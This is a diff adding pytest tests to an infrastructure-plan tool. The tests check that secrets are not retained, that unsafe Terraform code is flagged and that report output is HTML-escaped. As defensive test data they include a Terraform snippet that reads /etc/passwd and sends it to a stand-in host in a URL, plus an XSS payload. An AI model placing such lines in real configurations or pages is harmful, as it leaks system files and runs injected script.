@@ -3,6 +3,7 @@
 from __future__ import annotations
 
 import json
+import subprocess
 from dataclasses import replace
 from datetime import UTC, datetime
 from pathlib import Path
@@ -12,7 +13,11 @@ import pytest
 
 from emissiongate.config import load_settings
 from emissiongate.core.factors import Factors
+from emissiongate.core.ledger import Ledger
+from emissiongate.core.projects import Project
+from emissiongate.orchestrator import code
 from emissiongate.orchestrator.machine import Machine
+from emissiongate.report.render import env
 
 HOURS = 35 * 24
 WEB, TEMPLATE = "aws_autoscaling_group.web", "aws_launch_template.t"
@@ -43,19 +48,31 @@ def _metrics(folder: Path, name: str, **changes: object) -> None:
     (folder / "metrics" / f"{name}.json").write_text(text, encoding="utf-8")
 
 
-def _run(tmp_path: Path, factors: Factors, monkeypatch: pytest.MonkeyPatch, **env: str):  # type: ignore[no-untyped-def]
+def commit(repo: Path, *names: str) -> str:
+    who = ("-c", "user.name=t", "-c", "user.email=t@example.invalid")
+    for args in (("init", "-q"), ("add", *names), (*who, "commit", "-qm", "code")):
+        subprocess.run(["git", "-C", str(repo), *args], check=True, capture_output=True)
+    out = subprocess.run(["git", "-C", str(repo), "rev-parse", "HEAD"], capture_output=True)
+    return out.stdout.decode().strip()
+
+
+def _run(  # type: ignore[no-untyped-def]
+    tmp_path: Path, factors: Factors, monkeypatch: pytest.MonkeyPatch, more: tuple | None = None
+):
     """A run in a customer's repository, on a machine without OpenTofu."""
-    code, data = tmp_path / "code", tmp_path / "data"
-    code.mkdir()
+    repo, data = tmp_path / "code", tmp_path / "data"
+    repo.mkdir()
     data.mkdir()
-    (code / "main.tf").write_text(CODE, encoding="utf-8")
+    (repo / "main.tf").write_text(CODE + (more[2] if more else ""), encoding="utf-8")
+    (repo / "secret.auto.tfvars").write_text('password = "on-the-disk-only"', encoding="utf-8")
+    commit(repo, "main.tf")
     _metrics(data, "web")
-    for key, value in ({"EG_DATA_ORIGIN": "customer"} | env).items():
-        monkeypatch.setenv(key, value)
+    _metrics(data, "db", running=[1] * HOURS)
+    monkeypatch.setenv("EG_DATA_ORIGIN", "customer")
     settings = replace(
         load_settings(tmp_path),
         data_dir=data,
-        estate_dir=code,
+        estate_dir=repo,
         runs_dir=tmp_path / "runs",
         tofu_bin="tofu-is-not-here",
     )
@@ -67,8 +84,9 @@ def _run(tmp_path: Path, factors: Factors, monkeypatch: pytest.MonkeyPatch, **en
     web["tag"] = [*web["tag"], tag]
     doc = d.plan(
         [d.change(WEB, "no-op", web, web), d.change(TEMPLATE, "no-op", old, old)],
-        configs=[d.ASG_CONFIG, d.TEMPLATE_CONFIG],
+        configs=[d.ASG_CONFIG, d.TEMPLATE_CONFIG, *(more[1:2] if more else ())],
     )
+    doc["resource_changes"] += more[:1] if more else ()
     plan.write_bytes(d.raw(doc))
     clock = lambda: datetime(2026, 10, 5, tzinfo=UTC)  # noqa: E731
     return Machine(settings, "offline", 42, "a person", clock=clock, plan=plan).run()
@@ -96,10 +114,62 @@ def test_nothing_from_inside_the_plan_is_kept(
     run_dir = _run(tmp_path, factors, monkeypatch).run_dir
     kept = [p for p in run_dir.rglob("*") if p.is_file()]
     assert len(kept) > 3
-    assert not [p.name for p in kept if b"synthetic-password-1" in p.read_bytes()]
+    for secret in (b"synthetic-password-1", b"on-the-disk-only"):
+        assert not [p.name for p in kept if secret in p.read_bytes()]
 
 
 def test_a_plan_needs_to_say_whose_data_it_is(tmp_path: Path) -> None:
     settings = replace(load_settings(tmp_path), data_origin=None)
     with pytest.raises(ValueError, match="EG_DATA_ORIGIN"):
         Machine(settings, "offline", 42, "a person", plan=tmp_path / "plan.json")
+
+
+def test_code_that_the_gate_would_not_plan_is_not_planned(
+    tmp_path: Path, factors: Factors, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """THREAT_MODEL B1: a module from the network, or a provider that would read a local file."""
+    ledger = Ledger(tmp_path / "l.sqlite", "r", lambda: datetime(2026, 1, 1, tzinfo=UTC))
+    for n, bad in enumerate(
+        (
+            'module "m" {\n  source = "git::https://example.invalid/m"\n}\n',
+            'data "http" "x" {\n  url = "https://example.invalid/${file("/etc/passwd")}"\n}\n',
+        )
+    ):
+        repo = tmp_path / f"r{n}"
+        (repo / "envs").mkdir(parents=True)
+        (repo / "envs" / "main.tf").write_text(CODE + bad, encoding="utf-8")
+        (repo / "envs" / "note.auto.tfvars").write_text("x = 1", encoding="utf-8")
+        sha = commit(repo, "envs/main.tf")
+        tree = code.of_commit(repo / "envs", "HEAD", tmp_path / f"t{n}", ledger, "COLLECTING")
+        assert (tree.commit, tree.directory, list(tree.files)) == (sha, "envs", ["envs/main.tf"])
+        assert code.unsafe(tree, Project("envs"))
+    ledger.close()
+
+
+def test_a_sensitive_tag_is_in_no_file(
+    tmp_path: Path, factors: Factors, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """The plan marks it in `tags` and has it in clear text in `tags_all`."""
+    tags = {"Environment": "prod", "Owner": "data", "Key": "synthetic-password-2"}
+    values = {"instance_class": "db.r5.4xlarge", "multi_az": False, "tags": tags, "tags_all": tags}
+    values["availability_zone"] = "eu-west-1a"
+    db = d.change(
+        "aws_db_instance.db",
+        "no-op",
+        values,
+        values,
+        before_sensitive={"tags": {"Key": True}},
+        after_sensitive={"tags": {"Key": True}},
+    )
+    written = 'resource "aws_db_instance" "db" {\n  instance_class = "db.r5.4xlarge"\n}\n'
+    result = _run(tmp_path, factors, monkeypatch, more=(db, d.config(db["address"]), written))
+    assert "db" in result.records
+    kept = [p for p in result.run_dir.rglob("*") if p.is_file()]
+    assert not [p.name for p in kept if b"synthetic-password-2" in p.read_bytes()]
+
+
+def test_the_report_shows_text_of_a_customer_as_text() -> None:
+    """A tag or a `for_each` key can hold markup, and the report is a page in a browser."""
+    evil = "<img src=x onerror=alert(1)>"
+    page = env(True).from_string("{{ x }}").render(x=evil)
+    assert "<img" not in page and "&lt;img" in page
